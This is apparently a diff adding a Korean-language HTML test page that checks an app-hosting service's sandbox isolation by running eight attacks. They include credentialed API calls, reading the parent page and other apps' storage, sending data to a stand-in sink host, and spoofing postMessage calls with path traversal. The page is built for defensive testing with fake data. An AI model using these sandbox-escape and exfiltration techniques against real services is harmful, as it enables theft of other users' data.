@@ -1,0 +1,322 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>격리 공격 비교</title>
+<style>
+body{font-family:system-ui,sans-serif;margin:0;padding:16px;background:#fffaf2;color:#333;line-height:1.5}
+h1{font-size:20px;margin:0 0 4px}
+p{margin:0 0 8px;font-size:14px}
+button{display:block;width:100%;min-height:48px;margin:12px 0;border:0;border-radius:12px;background:#333;color:#fff;font-size:16px}
+button:disabled{background:#999}
+table{width:100%;border-collapse:collapse;font-size:14px;background:#fff}
+th,td{border:1px solid #ddd;padding:8px;text-align:left;vertical-align:top}
+td small{display:block;color:#666;word-break:break-all}
+[data-result=open]{color:#b00020;font-weight:700}
+[data-result=blocked]{color:#1b6e2c;font-weight:700}
+[data-result=unknown]{color:#8a5a00;font-weight:700}
+</style>
+</head>
+<body>
+<!--
+  서비스 격리를 확인하는 테스트용 앱. 방법과 결과: docs/isolation-comparison.md
+  테스트 계정으로만 엽니다. 밖으로 보내는 값은 가짜 글자(TEST-1234)뿐입니다.
+  판정은 오류가 났는지가 아니라 실제 결과(읽은 내용, 테스트 서버 도착)로 하고, 확인할 수 없으면 "확인 못 함"으로 둡니다.
+-->
+<h1>격리 공격 비교</h1>
+<p>테스트 계정과 가짜 데이터로만 써 주세요.</p>
+<p id="msg" role="status"></p>
+<button id="go">공격 8가지 차례로 실행</button>
+<table>
+  <thead><tr><th>번호</th><th>항목</th><th>결과</th></tr></thead>
+  <tbody id="rows"></tbody>
+</table>
+
+<script id="config">
+var CONFIG = {
+  service: "https://ourkit.app", // 서비스 주소
+  sink: "https://sink.example", // 공격이 데이터를 보내는 테스트 서버
+  probe: "https://sink.example", // 같은 테스트 서버에 도착 여부를 묻는 주소(이미지)
+  victim: "00000000-0000-0000-0000-000000000000", // 피해 앱 id
+  wait: 5000 // 도착을 기다리는 시간(ms)
+};
+</script>
+<script>
+var ITEMS = [
+  ["1", "로그인 권한으로 서비스 API 호출"],
+  ["2", "서비스 화면의 내용 읽기"],
+  ["3", "다른 앱의 저장소 읽기"],
+  ["4", "외부 서버로 fetch 전송"],
+  ["5", "외부 서버로 폼 전송"],
+  ["6", "서비스 화면 전체를 다른 주소로 이동"],
+  ["7", "메시지를 조작해 다른 앱의 데이터 요청"],
+  ["8", "iframe을 외부 주소로 이동"],
+  ["save", "정상: localStorage 저장·새로고침 뒤 복원"]
+];
+var LABEL = { open: "뚫림", blocked: "막힘", unknown: "확인 못 함", ok: "정상", broken: "고장" };
+var MARK = "VICTIM-";
+var KEY = "attack-state";
+var store = window.localStorage; // 3번이 localStorage 를 건드리므로 처음 것을 들고 있음
+var state = null;
+try { state = JSON.parse(store.getItem(KEY)); } catch (e) {}
+
+var $ = function (id) { return document.getElementById(id); };
+var sleep = function (ms) { return new Promise(function (r) { setTimeout(r, ms); }); };
+var why = function (e) { return e && e.name ? e.name + ": " + e.message : String(e); };
+function save() { store.setItem(KEY, JSON.stringify(state)); }
+function say(t) { $("msg").textContent = t; }
+function draw() {
+  $("rows").textContent = "";
+  ITEMS.forEach(function (it) {
+    var r = state && state.results[it[0]];
+    var tr = document.createElement("tr");
+    tr.id = "r-" + it[0];
+    var cells = [it[0] === "save" ? "–" : it[0], it[1], r ? LABEL[r.result] : ""];
+    cells.forEach(function (t) { tr.appendChild(document.createElement("td")).textContent = t; });
+    if (r) {
+      tr.lastChild.dataset.result = r.result;
+      tr.lastChild.appendChild(document.createElement("small")).textContent = r.detail;
+    }
+    $("rows").appendChild(tr);
+  });
+  $("go").disabled = !!(state && !state.done);
+}
+function record(n, result, detail) {
+  state.results[n] = { result: result, detail: String(detail).slice(0, 400) };
+  state.flight = null;
+  save();
+  draw();
+}
+
+// 보안 규칙에 걸린 기록(참고용 근거). 판정에는 쓰지 않습니다.
+var blockedBy = [];
+document.addEventListener("securitypolicyviolation", function (e) { blockedBy.push(e.effectiveDirective); });
+function rules() { return blockedBy.length ? " · 걸린 규칙: " + Array.from(new Set(blockedBy)).join(", ") : ""; }
+
+// ── 테스트 서버 ──
+var hitUrl = function (n) { return CONFIG.sink + "/hit?run=" + state.run + "&a=" + n + "&d=TEST-1234"; };
+/** 이미지 너비로 답을 받음: 2 = 도착함, 1 = 아직. 못 물어봤으면 null */
+function ask(path) {
+  return new Promise(function (done) {
+    var img = new Image();
+    var t = setTimeout(function () { done(null); }, 8000);
+    img.onload = function () { clearTimeout(t); done(img.naturalWidth === 2); };
+    img.onerror = function () { clearTimeout(t); done(null); };
+    img.src = CONFIG.probe + path + "&t=" + Date.now() + Math.random();
+  });
+}
+async function arrived(n) {
+  var end = Date.now() + CONFIG.wait;
+  var last = null;
+  do {
+    last = await ask("/status.svg?run=" + state.run + "&a=" + n);
+    if (last) return true;
+    await sleep(250);
+  } while (Date.now() < end);
+  return last;
+}
+async function judge(n, note) {
+  var a = await arrived(n);
+  if (a === null) record(n, "unknown", "테스트 서버에 물어보지 못함" + note);
+  else record(n, a ? "open" : "blocked", (a ? "테스트 서버에 도착함" : "테스트 서버에 도착하지 않음") + note);
+}
+
+// ── 공격 ──
+async function attack1() {
+  var got = [], fail = [];
+  try {
+    var me = await (await fetch(CONFIG.service + "/v1/me", { credentials: "include" })).json();
+    if (me && me.id) got.push("읽음 " + me.id); else fail.push("읽기 응답: " + JSON.stringify(me).slice(0, 80));
+  } catch (e) { fail.push("읽기 " + why(e)); }
+  try {
+    var r = await fetch(CONFIG.service + "/v1/spaces", {
+      method: "POST", credentials: "include", headers: { "content-type": "application/json" },
+      body: JSON.stringify({ name: "공격-" + state.run, kind: "friends" })
+    });
+    var s = await r.json();
+    if (r.ok && s.id) got.push("공간을 만듦 " + s.id); else fail.push("쓰기 응답 " + r.status);
+  } catch (e) { fail.push("쓰기 " + why(e)); }
+  record("1", got.length ? "open" : "blocked", got.concat(fail).join(" / ") + rules());
+}
+async function attack2() {
+  var text = "", err = "";
+  [function () { return window.parent; }, function () { return window.top; }].forEach(function (w) {
+    try { if (w() !== window) text = text || w().document.body.innerText.trim(); } catch (e) { err = why(e); }
+  });
+  record("2", text ? "open" : "blocked", text ? "읽은 글: " + text.replace(/\s+/g, " ").slice(0, 200) : err || "읽은 글 없음");
+}
+async function attack3() {
+  var found = "", notes = [];
+  var look = function (name, get) {
+    try {
+      var s = get();
+      for (var i = 0; i < s.length; i++) {
+        var v = String(s.getItem(s.key(i)));
+        if (s.key(i) !== KEY && v.indexOf(MARK) >= 0) found = found || name + "에서 읽음: " + v.slice(0, 100);
+      }
+      notes.push(name + ": 피해 앱 값 없음");
+    } catch (e) { notes.push(name + ": " + e.name); }
+  };
+  look("localStorage", function () { return window.localStorage; });
+  look("부모 localStorage", function () { return window.parent.localStorage; });
+  var f = document.createElement("iframe");
+  document.body.appendChild(f);
+  look("새 iframe localStorage", function () { return f.contentWindow.localStorage; });
+  // 연결 코드가 바꿔 끼운 localStorage 를 걷어 내고 브라우저 원래 것을 찾아봄
+  look("원래 localStorage", function () {
+    var own = Object.getOwnPropertyDescriptor(window, "localStorage");
+    try {
+      delete window.localStorage;
+      var d = Object.getOwnPropertyDescriptor(Object.getPrototypeOf(window), "localStorage");
+      var s = d && d.get ? d.get.call(window) : window.localStorage;
+      if (!s) throw new ReferenceError("없음");
+      return s;
+    } finally { if (own) try { Object.defineProperty(window, "localStorage", own); } catch (e) {} }
+  });
+  f.remove();
+  record("3", found ? "open" : "blocked", found || notes.join(" / "));
+}
+async function attack4() {
+  var note = "";
+  try { await fetch(hitUrl("4"), { method: "POST", mode: "no-cors", body: "TEST-1234" }); } catch (e) { note = " · " + why(e); }
+  await judge("4", note + rules());
+}
+function submitForm(n, target) {
+  var f = document.createElement("form");
+  f.method = "POST";
+  f.action = hitUrl(n);
+  if (target) f.target = target;
+  f.innerHTML = '<input name="d" value="TEST-1234">';
+  document.body.appendChild(f);
+  f.submit();
+  f.remove();
+}
+async function attack5() {
+  var i = document.createElement("iframe");
+  i.name = "form-target";
+  i.hidden = true;
+  document.body.appendChild(i);
+  submitForm("5", "form-target");
+  if (!(await arrived("5"))) submitForm("5"); // 숨은 iframe 이 막혔으면 이 화면 자체로 보냄
+  await judge("5", rules());
+  i.remove();
+}
+async function attack6() {
+  var notes = [];
+  var ways = [
+    function () { window.top.location.href = hitUrl("6"); },
+    function () { window.open(hitUrl("6"), "_top"); },
+    function () {
+      var a = document.createElement("a");
+      a.href = hitUrl("6"); a.target = "_top";
+      document.body.appendChild(a); a.click(); a.remove();
+    }
+  ];
+  for (var k = 0; k < ways.length; k++) {
+    try { ways[k](); } catch (e) { notes.push(e.name); }
+    await sleep(700);
+  }
+  await judge("6", notes.length ? " · " + notes.join(", ") : "");
+}
+async function attack7() {
+  var V = CONFIG.victim, id = 900000, sent = {}, replies = {};
+  // 연결 코드가 답을 먼저 받아 숨기므로(stopImmediatePropagation) 잠시 그 기능을 꺼서 엿들음
+  var stop = Event.prototype.stopImmediatePropagation;
+  Event.prototype.stopImmediatePropagation = function () {};
+  var hear = function (e) { if (e.data && e.data.__ourkit === 1 && sent[e.data.id]) replies[e.data.id] = JSON.stringify(e.data); };
+  window.addEventListener("message", hear);
+  var send = function (method, args, more) {
+    id++;
+    sent[id] = method;
+    window.parent.postMessage(Object.assign({ __ourkit: 1, type: "call", id: id, method: method, args: args }, more), "*");
+    return id;
+  };
+  // 대조: 내 앱 데이터를 묻는 정상 요청. 여기에 답이 와야 아래 결과가 뜻이 있음
+  var control = send("collection.list", ["notes"]);
+  // 앱 id 를 바꿔치기
+  var extra = { appId: V, app: V, as: { kind: "member", appId: V } };
+  send("collection.list", ["notes"], extra);
+  send("shared.get", ["victim-secret"], extra);
+  send("collection.list", ["notes", V]);
+  send("collection.list", [{ appId: V, name: "notes" }]);
+  // 주소 조각을 끼워 다른 앱의 주소로 나가게 함
+  ["../../../" + V + "/data/collections/notes", "..%2f..%2f..%2f" + V + "%2fdata%2fcollections%2fnotes", "../../" + V + "/data/local"].forEach(function (path) {
+    send("collection.list", [path]);
+    send("shared.get", [path]);
+    send("me.get", [path]);
+    send("photo.get", [path]);
+  });
+  // 없는 함수
+  send("apps.data", [V, "notes"]);
+  send("constructor", [V]);
+  await sleep(Math.max(3000, CONFIG.wait));
+  window.removeEventListener("message", hear);
+  Event.prototype.stopImmediatePropagation = stop;
+  var all = Object.keys(replies).filter(function (k) { return +k !== control; }).map(function (k) { return replies[k]; });
+  var hit = all.concat(replies[control] || "").filter(function (r) { return r.indexOf(MARK) >= 0; })[0];
+  var note = "조작한 메시지 " + (id - 900001) + "개, 답 " + all.length + "개(거절 " + all.filter(function (r) { return r.indexOf('"ok":false') >= 0; }).length + "개), 정상 요청 답 " + (replies[control] ? "있음" : "없음");
+  if (hit) record("7", "open", "받은 값: " + hit.slice(0, 200));
+  // 연결 코드가 있는데 정상 요청에도 답이 없으면 공격이 닿지 않은 것이라 막혔다고 할 수 없음
+  else if (window.ourkit && !replies[control]) record("7", "unknown", note);
+  else record("7", "blocked", note + ", 피해 앱 값 없음");
+}
+async function reloadCheck() {
+  store.setItem("attack-saved", state.run);
+  await sleep(1000);
+  location.reload();
+  await sleep(10000);
+  record("save", "broken", "새로고침되지 않음");
+}
+async function attack8() {
+  await sleep(1500); // 진행 상태가 저장되고 안내를 읽을 시간
+  location.href = hitUrl("8");
+  await judge("8", rules());
+}
+var RUN = { 1: attack1, 2: attack2, 3: attack3, 4: attack4, 5: attack5, 6: attack6, 7: attack7, save: reloadCheck, 8: attack8 };
+var ORDER = ["1", "2", "3", "4", "5", "6", "7", "save", "8"];
+
+async function run() {
+  draw();
+  // 도중에 화면이 바뀌었다가 돌아온 경우: 화면을 옮기는 공격이면 그 결과부터 판정, 아니면 아래에서 다시 실행
+  if (state.flight === "save") {
+    var back = store.getItem("attack-saved") === state.run;
+    record("save", back ? "ok" : "broken", back ? "저장한 값이 새로고침 뒤에도 있음" : "저장한 값이 사라짐");
+  } else if (["5", "6", "8"].indexOf(state.flight) >= 0) {
+    await judge(state.flight, " · 화면을 떠났다가 다시 열림");
+  }
+  for (var k = 0; k < ORDER.length; k++) {
+    var n = ORDER[k];
+    if (state.results[n]) continue;
+    say((n === "save" ? "새로고침 확인" : n + "번") + " 실행 중… 이 자리가 비거나 오류로 바뀐 채 5초가 지나면 화면을 새로고침하세요. 이어서 진행돼요.");
+    blockedBy = [];
+    state.flight = n;
+    save();
+    try { await RUN[n](); } catch (e) { record(n, "unknown", "실행 오류 " + why(e)); }
+  }
+  state.done = true;
+  save();
+  draw();
+  say("끝났어요. 실행 번호 " + state.run);
+  var short = ORDER.map(function (n) { return n + ":" + state.results[n].result; }).join(",");
+  ask("/report.svg?run=" + state.run + "&r=" + encodeURIComponent(short));
+}
+$("go").onclick = async function () {
+  $("go").disabled = true;
+  state = { run: Math.random().toString(36).slice(2, 10), results: {}, flight: null, done: false };
+  // 테스트 서버에 닿지 않으면 "막힘"과 구별할 수 없으므로 시작하지 않습니다.
+  if ((await ask("/control.svg?run=" + state.run)) !== true) {
+    state = null;
+    $("go").disabled = false;
+    say("테스트 서버에 연결되지 않아 시작하지 않았어요. 주소와 서버를 확인해 주세요.");
+    return;
+  }
+  save();
+  run();
+};
+draw();
+if (state && !state.done) run();
+else if (state) say("끝났어요. 실행 번호 " + state.run);
+</script>
+</body>
+</html>
